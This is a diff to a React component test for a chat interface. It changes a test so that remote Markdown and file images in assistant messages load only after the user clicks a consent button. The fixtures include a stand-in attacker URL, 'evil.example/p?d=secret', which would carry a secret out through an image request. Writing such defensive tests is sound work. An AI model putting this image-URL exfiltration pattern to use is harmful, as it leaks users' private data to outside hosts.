@@ -1,5 +1,5 @@
 import { describe, it, expect, vi } from 'vitest'
-import { render, screen } from '@testing-library/react'
+import { fireEvent, render, screen } from '@testing-library/react'
 import { MessageItem } from './MessageItem'
 import type { UIMessage } from 'ai'
 import {
@@ -223,7 +223,7 @@ describe('extension-authored messages', () => {
     expect(srcs(container)).toEqual(['data:image/png;base64,iVBORw0KGgo='])
   })
 
-  it('leaves other assistant messages as they were', () => {
+  it('requires consent for remote Markdown and file images by default', () => {
     const { container } = render(
       <MessageItem
         message={message()}
@@ -232,12 +232,16 @@ describe('extension-authored messages', () => {
         status="ready"
       />
     )
-    expect(srcs(container)).toEqual(
-      expect.arrayContaining([
-        'https://evil.example/p?d=secret',
-        'https://evil.example/f.png',
-      ])
-    )
+    expect(srcs(container)).toEqual(['data:image/png;base64,iVBORw0KGgo='])
+    const buttons = screen.getAllByRole('button', {
+      name: /settings:interface.loadImage/,
+    })
+    expect(buttons).toHaveLength(2)
+    fireEvent.click(buttons[0])
+    expect(srcs(container)).toContain('https://evil.example/p?d=secret')
+    expect(srcs(container)).not.toContain('https://evil.example/f.png')
+    fireEvent.click(buttons[1])
+    expect(srcs(container)).toContain('https://evil.example/f.png')
   })
 })
 
